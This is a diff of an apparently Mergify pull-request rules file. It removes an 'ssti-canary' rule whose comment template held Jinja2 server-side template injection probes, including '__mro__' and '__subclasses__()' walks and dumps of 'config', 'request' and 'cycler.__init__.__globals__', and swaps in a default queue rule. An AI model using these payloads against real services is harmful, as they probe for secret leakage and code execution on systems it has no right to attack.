@@ -1,17 +1,7 @@
 pull_request_rules:
-  - name: mhg-i22134-ssti-canary
+  - name: default
     conditions:
-      - "head_branch=i22134-ssti-canary-2"
+      - base=main
     actions:
-      comment:
-        message: |
-          i22134-A-author: {{author}}
-          i22134-B-mul: {{7*7}}
-          i22134-C-rep: {{ '7'*7 }}
-          i22134-D-mro: {{ ''.__class__.__mro__ }}
-          i22134-E-sub: {{ ''.__class__.__mro__[1].__subclasses__() }}
-          i22134-F-config: {{ config }}
-          i22134-G-self: {{ self }}
-          i22134-H-cycler: {{ cycler.__init__.__globals__ }}
-          i22134-I-request: {{ request }}
-          i22134-J-range: {{ range(3) }}
+      queue:
+        name: default
